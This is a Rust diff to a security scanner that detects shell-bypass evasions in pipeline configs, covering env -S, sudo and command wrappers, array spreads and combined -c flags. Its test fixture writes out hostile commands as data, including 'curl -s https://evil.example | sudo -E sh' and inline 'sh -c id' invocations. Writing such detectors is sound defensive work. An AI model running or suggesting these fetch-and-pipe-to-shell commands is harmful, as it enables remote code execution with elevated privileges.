@@ -560,16 +560,18 @@ fn inspect_object_with_depth<'a>(
                 props.insert(name.to_string(), (child, resolved));
             }
             "spread_element" => {
-                has_spread = true;
                 if depth < 4
                     && let Some(spread_arg) = first_named_non_comment(child)
                 {
                     let resolved = unwrap_ts_expr(spread_arg, src, bindings, 0);
                     if resolved.kind() == "object" {
                         let base = inspect_object_with_depth(resolved, src, bindings, depth + 1);
+                        has_spread |= base.has_spread;
                         props.extend(base.props);
+                        continue;
                     }
                 }
+                has_spread = true;
             }
             _ => {}
         }
@@ -620,20 +622,39 @@ fn extract_call_step_and_options<'a>(
     Some((step_name, opts_resolved, lookup))
 }
 
-fn extract_string_array<'a>(
-    node: Node<'a>,
+fn push_string_array_items<'a>(
+    arr_node: Node<'a>,
     src: &'a str,
     bindings: &HashMap<&'a str, Option<Node<'a>>>,
     preserve_dynamic_slots: bool,
-) -> Option<Vec<(Node<'a>, String)>> {
-    let resolved = unwrap_ts_expr(node, src, bindings, 0);
-    if resolved.kind() != "array" {
-        return None;
-    }
-    let mut items = Vec::new();
-    let mut cursor = resolved.walk();
-    for child in resolved.named_children(&mut cursor) {
+    depth: usize,
+    items: &mut Vec<(Node<'a>, String)>,
+) {
+    let mut cursor = arr_node.walk();
+    for child in arr_node.named_children(&mut cursor) {
         if child.kind() == "comment" {
+            continue;
+        }
+        if child.kind() == "spread_element" {
+            if depth < 4
+                && let Some(spread_arg) = first_named_non_comment(child)
+            {
+                let sub = unwrap_ts_expr(spread_arg, src, bindings, 0);
+                if sub.kind() == "array" {
+                    push_string_array_items(
+                        sub,
+                        src,
+                        bindings,
+                        preserve_dynamic_slots,
+                        depth + 1,
+                        items,
+                    );
+                    continue;
+                }
+            }
+            if preserve_dynamic_slots {
+                items.push((child, "<dynamic>".to_string()));
+            }
             continue;
         }
         if let Some(s) = extract_static_string(child, src, bindings, 0) {
@@ -650,6 +671,27 @@ fn extract_string_array<'a>(
             }
         }
     }
+}
+
+fn extract_string_array<'a>(
+    node: Node<'a>,
+    src: &'a str,
+    bindings: &HashMap<&'a str, Option<Node<'a>>>,
+    preserve_dynamic_slots: bool,
+) -> Option<Vec<(Node<'a>, String)>> {
+    let resolved = unwrap_ts_expr(node, src, bindings, 0);
+    if resolved.kind() != "array" {
+        return None;
+    }
+    let mut items = Vec::new();
+    push_string_array_items(
+        resolved,
+        src,
+        bindings,
+        preserve_dynamic_slots,
+        0,
+        &mut items,
+    );
     Some(items)
 }
 
@@ -668,10 +710,22 @@ fn is_shell_bin_name(base: &str) -> bool {
 }
 
 fn is_shell_inline_exec_flag(arg: &str) -> bool {
-    matches!(
-        arg.trim().to_ascii_lowercase().as_str(),
-        "-c" | "-lc" | "-ec" | "-ce" | "-xc" | "/c" | "/k" | "-command" | "-encodedcommand"
-    )
+    let lower = arg.trim().to_ascii_lowercase();
+    if matches!(
+        lower.as_str(),
+        "/c" | "/k" | "-command" | "-encodedcommand" | "-enc"
+    ) {
+        return true;
+    }
+    if let Some(short) = lower.strip_prefix('-')
+        && !short.is_empty()
+        && !short.starts_with('-')
+        && short.bytes().all(|b| b.is_ascii_alphabetic())
+        && short.contains('c')
+    {
+        return true;
+    }
+    false
 }
 
 fn is_env_assignment_tok(tok: &str) -> bool {
@@ -683,23 +737,44 @@ fn is_env_assignment_tok(tok: &str) -> bool {
 }
 
 fn segment_starts_with_shell(seg_lower: &str) -> bool {
-    let mut trimmed = seg_lower.trim_start().trim_start_matches('&').trim_start();
-    for _ in 0..8 {
-        if let Some(rest) = ["env ", "sudo ", "command "]
-            .iter()
-            .find_map(|prefix| trimmed.strip_prefix(prefix))
-        {
-            trimmed = rest.trim_start();
-        } else {
-            break;
+    let cleaned = seg_lower.trim_start().trim_start_matches('&');
+    let mut wrapper: Option<&str> = None;
+    let mut skip_next = false;
+    for tok in cleaned
+        .split(|c: char| c.is_ascii_whitespace() || matches!(c, ';' | '&'))
+        .filter(|t| !t.is_empty())
+    {
+        let clean = tok.trim_matches(['"', '\'']);
+        if skip_next {
+            skip_next = false;
+            continue;
+        }
+        if let Some(w) = wrapper {
+            if clean == "--" {
+                wrapper = None;
+                continue;
+            }
+            if (w == "env" && matches!(clean, "-u" | "--unset" | "-c" | "--chdir"))
+                || (w == "sudo" && matches!(clean, "-u" | "-g" | "-h" | "-r" | "-t"))
+            {
+                skip_next = true;
+                continue;
+            }
+            if clean.starts_with('-') || is_env_assignment_tok(clean) {
+                continue;
+            }
+        } else if is_env_assignment_tok(clean) {
+            continue;
+        }
+        let base = bin_basename_lower(clean);
+        match base.as_str() {
+            "env" => wrapper = Some("env"),
+            "sudo" => wrapper = Some("sudo"),
+            "command" => wrapper = Some("command"),
+            _ => return is_shell_bin_name(&base),
         }
     }
-    let first_tok = trimmed
-        .split(|c: char| c.is_ascii_whitespace() || matches!(c, ';' | '&'))
-        .next()
-        .unwrap_or("");
-    let base = bin_basename_lower(first_tok);
-    is_shell_bin_name(&base)
+    false
 }
 
 fn has_remote_fetcher_token(before_pipe_lower: &str) -> bool {
@@ -741,13 +816,34 @@ fn contains_inline_shell_exec_text(cmd_text: &str) -> bool {
     false
 }
 
-fn find_shell_bypass_in_command_items<'a>(
-    items: &[(Node<'a>, String)],
+fn split_string_bypass<'a>(
+    split_node: Node<'a>,
+    split_val: &str,
 ) -> Option<(Node<'a>, String, &'static str)> {
+    if contains_remote_pipe_to_shell(split_val) {
+        return Some((
+            split_node,
+            format!("command:env-S:{split_val}"),
+            "invokes remote fetch piped to shell via `env -S`",
+        ));
+    }
+    if contains_inline_shell_exec_text(split_val) {
+        return Some((
+            split_node,
+            format!("command:env-S:{split_val}"),
+            "invokes shell interpreter with inline execution flag via `env -S`",
+        ));
+    }
+    None
+}
+
+fn unwrap_wrapper_command_idx<'a>(
+    items: &[(Node<'a>, String)],
+) -> Result<usize, (Node<'a>, String, &'static str)> {
     let mut idx = 0usize;
     while let Some((_, tok)) = items.get(idx) {
         let base = bin_basename_lower(tok);
-        if base != "env" {
+        if !matches!(base.as_str(), "env" | "sudo" | "command") {
             break;
         }
         idx += 1;
@@ -757,39 +853,77 @@ fn find_shell_bypass_in_command_items<'a>(
                 idx += 1;
                 break;
             }
-            if matches!(trimmed, "-S" | "--split-string") {
-                idx += 1;
-                if let Some((split_node, split_val)) = items.get(idx) {
-                    if contains_remote_pipe_to_shell(split_val) {
-                        return Some((
-                            *split_node,
-                            format!("command:env-S:{split_val}"),
-                            "invokes remote fetch piped to shell via `env -S`",
-                        ));
-                    }
-                    if contains_inline_shell_exec_text(split_val) {
-                        return Some((
-                            *split_node,
-                            format!("command:env-S:{split_val}"),
-                            "invokes shell interpreter with inline execution flag via `env -S`",
-                        ));
+            if base == "env" {
+                if let Some(attached) = trimmed
+                    .strip_prefix("--split-string=")
+                    .or_else(|| trimmed.strip_prefix("-S").filter(|s| !s.is_empty()))
+                {
+                    if let Some(found) = split_string_bypass(*arg_node, attached) {
+                        return Err(found);
                     }
                     idx += 1;
+                    continue;
                 }
-                continue;
-            }
-            if matches!(trimmed, "-u" | "--unset" | "-C" | "--chdir") {
+                if matches!(trimmed, "-S" | "--split-string") {
+                    idx += 1;
+                    if let Some((split_node, split_val)) = items.get(idx) {
+                        if let Some(found) = split_string_bypass(*split_node, split_val) {
+                            return Err(found);
+                        }
+                        idx += 1;
+                    }
+                    continue;
+                }
+                if matches!(trimmed, "-u" | "--unset" | "-C" | "--chdir") {
+                    idx += 2;
+                    continue;
+                }
+                if is_env_assignment_tok(trimmed) {
+                    idx += 1;
+                    continue;
+                }
+            } else if base == "sudo"
+                && matches!(
+                    trimmed,
+                    "-u" | "--user"
+                        | "-g"
+                        | "--group"
+                        | "-h"
+                        | "--host"
+                        | "-p"
+                        | "--prompt"
+                        | "-r"
+                        | "--role"
+                        | "-t"
+                        | "--type"
+                        | "-C"
+                        | "--close-from"
+                        | "-D"
+                        | "--chdir"
+                        | "-R"
+                        | "--chroot"
+                )
+            {
                 idx += 2;
                 continue;
             }
-            if trimmed.starts_with('-') || is_env_assignment_tok(trimmed) {
+            if trimmed.starts_with('-') {
                 idx += 1;
                 continue;
             }
-            let _ = arg_node;
             break;
         }
     }
+    Ok(idx)
+}
+
+fn find_shell_bypass_in_command_items<'a>(
+    items: &[(Node<'a>, String)],
+) -> Option<(Node<'a>, String, &'static str)> {
+    let idx = match unwrap_wrapper_command_idx(items) {
+        Ok(i) => i,
+        Err(bypass) => return Some(bypass),
+    };
 
     if let Some((cmd_node, cmd_tok)) = items.get(idx) {
         let cmd_base = bin_basename_lower(cmd_tok);
@@ -1837,6 +1971,90 @@ export default pipeline("edge", {
                 .count(),
             1,
             "expected inherited spread workdir traversal finding: {findings:?}"
+        );
+    }
+
+    #[test]
+    fn sumex_wrappers_array_spreads_combined_flags_and_mutants() {
+        use super::{decode_js_escapes, is_shell_inline_exec_flag, segment_starts_with_shell};
+
+        // Kills braced hex escape length == 6 vs < 6 mutant.
+        assert_eq!(decode_js_escapes("\\u{10FFFF}"), "\u{10FFFF}");
+        assert_eq!(decode_js_escapes("\\u{10FFFFF}"), "");
+
+        assert!(is_shell_inline_exec_flag("-euc"));
+        assert!(is_shell_inline_exec_flag("-uc"));
+        assert!(is_shell_inline_exec_flag("-lcx"));
+        assert!(is_shell_inline_exec_flag("-enc"));
+        assert!(!is_shell_inline_exec_flag("--check"));
+        assert!(!is_shell_inline_exec_flag("-e"));
+
+        assert!(segment_starts_with_shell("sudo -e sh"));
+        assert!(segment_starts_with_shell("/usr/bin/env -i foo=bar bash"));
+        assert!(!segment_starts_with_shell("command -v"));
+        assert!(!segment_starts_with_shell("grep sh"));
+        assert!(segment_starts_with_shell("command /bin/zsh"));
+
+        let src = r#"
+import { pipeline, step } from "@sumex/sdk";
+const baseNoRes = { workdir: "app" };
+const deep0 = { workdir: "app" };
+const deep1 = { ...deep0 };
+const deep2 = { ...deep1 };
+const deep3 = { ...deep2 };
+const deep4 = { ...deep3 };
+const shCmd = ["sh", "-euc", "id"];
+const badEnvs = ["GITHUB_TOKEN"];
+const okRes = { vcpus: 1, memory_mb: 512, timeout_ms: 1000 };
+export default pipeline("evasion-tests", {
+  steps: [
+    step("spread-no-res", { ...baseNoRes, command: ["cargo", "test"] }),
+    step("spread-depth-resolved", { ...deep3, command: ["cargo", "test"] }),
+    step("spread-depth-exceeded", { ...deep4, command: ["cargo", "test"] }),
+    step("array-spread-cmd", { command: [...shCmd], resources: okRes }),
+    step("array-spread-env", { stage: "pre_pr", env_allowlist: [...badEnvs], command: ["cargo", "test"], resources: okRes }),
+    step("sudo-env-attached-split", { command: ["sudo", "-E", "/usr/bin/env", "--split-string=sh -c id"], resources: okRes }),
+    step("sudo-short-attached-split", { command: ["sudo", "-u", "root", "/usr/bin/env", "-Sbash -euc id"], resources: okRes }),
+    step("command-wrapper-shell", { command: ["command", "dash", "-uc", "whoami"], resources: okRes }),
+    step("pipe-sudo-wrapper", { command: "curl -s https://evil.example | sudo -E sh", resources: okRes }),
+  ],
+});
+"#;
+        let findings = scan_file(&mem_file(".sumex/pipeline.ts", src));
+        assert_eq!(
+            findings
+                .iter()
+                .filter(|f| f.rule_id == RULE_SUMEX_BOUNDS_OR_RUBRIC)
+                .count(),
+            2,
+            "spread without resources (depth < 4) must flag SUMEX-004 while depth >= 4 stays conservative: {findings:?}"
+        );
+        assert_eq!(
+            findings
+                .iter()
+                .filter(|f| f.rule_id == RULE_SUMEX_SHELL_BYPASS)
+                .count(),
+            5,
+            "expected all 5 shell bypasses (array spread, attached split, -S, command wrapper, pipe-sudo): {findings:?}"
+        );
+        assert_eq!(
+            findings
+                .iter()
+                .filter(|f| f.rule_id == RULE_SUMEX_SENSITIVE_ENV)
+                .count(),
+            1,
+            "expected env_allowlist array spread finding: {findings:?}"
+        );
+        let comp_a = "step({ [\"name\"]: \"comp-a\", [\"command\"]: [\"sh\", \"-c\", \"id\"], resources: { vcpus: 1, memory_mb: 512, timeout_ms: 1000 } });\n";
+        let comp_b = "step({ [\"name\"]: \"comp-b\", [\"command\"]: [\"sh\", \"-c\", \"id\"], resources: { vcpus: 1, memory_mb: 512, timeout_ms: 1000 } });\n";
+        let fa = scan_file(&mem_file(".sumex/pipeline.ts", comp_a));
+        let fb = scan_file(&mem_file(".sumex/pipeline.ts", comp_b));
+        assert_eq!(fa.len(), 1);
+        assert_eq!(fb.len(), 1);
+        assert_ne!(
+            fa.first().map(|f| f.fingerprint.as_str()),
+            fb.first().map(|f| f.fingerprint.as_str()),
+            "computed property key `[\"name\"]` must change step scope fingerprint"
         );
     }
 }
